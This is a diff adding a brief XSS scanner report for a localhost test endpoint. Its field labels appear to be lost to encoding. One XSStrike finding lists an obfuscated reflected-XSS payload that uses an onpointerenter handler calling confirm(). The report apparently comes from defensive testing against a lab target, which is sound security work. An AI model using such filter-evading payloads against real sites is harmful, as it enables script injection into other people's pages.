@@ -1,0 +1,26 @@
+XSS
+============================================================
+
+: http://localhost:8888/xss/reflect?q=test
+: 2026-05-26 18:28:37
+: scan_1779791264_28868
+
+:
+  XSStrike: 1 
+  Dalfox: 0 
+  : 1 
+
+:
+  Unknown: 1 
+
+:
+------------------------------------------------------------
+
+ #1
+  : XSStrike
+  URL: http://localhost:8888/xss/reflect
+  : q
+  Payload: <a%0dOnpOintErEntER%0a=%0aconfirm()//v3dm0s
+  : N/A
+  : N/A
+
